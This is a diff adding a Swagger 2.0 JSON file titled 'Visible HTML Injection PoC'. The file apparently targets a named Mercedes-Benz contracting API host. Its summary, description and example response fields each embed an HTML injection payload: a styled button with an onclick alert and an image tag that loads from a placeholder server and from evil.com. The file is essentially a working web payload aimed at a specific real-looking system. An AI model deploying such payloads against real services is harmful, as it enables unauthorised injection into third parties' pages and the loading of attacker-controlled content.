@@ -1,0 +1,31 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "version": "1.0.0",
+    "title": "Visible HTML Injection PoC",
+    "description": "Proof of Concept for visible HTML Injection"
+  },
+  "host": "dmsapi.intm.econtracting.mercedes-benz.com",
+  "basePath": "/archiveapi",
+  "schemes": [
+    "https"
+  ],
+  "paths": {
+    "/test": {
+      "get": {
+        "summary": "<button style=\"background:red;color:white;font-size:20px;padding:10px;\" onclick=\"alert('XSS Confirmed')\">Click Me!</button><img src=\"https://your-server.com/poc.png\" alt=\"XSS Test Image\" />",
+        "description": "<button style=\"background:red;color:white;font-size:20px;padding:10px;\" onclick=\"alert('XSS Confirmed')\">Click Me!</button><img src=\"https://your-server.com/poc.png\" alt=\"XSS Test Image\" />",
+        "responses": {
+          "200": {
+            "description": "Successful response",
+            "examples": {
+              "application/json": {
+                "message": "<button style=\"background:red;color:white;font-size:20px;padding:10px;\" onclick=\"alert('XSS Confirmed')\">Click Me!</button><img src=\"https://www.evil.com\" alt=\"XSS Test Image\" />"
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+}
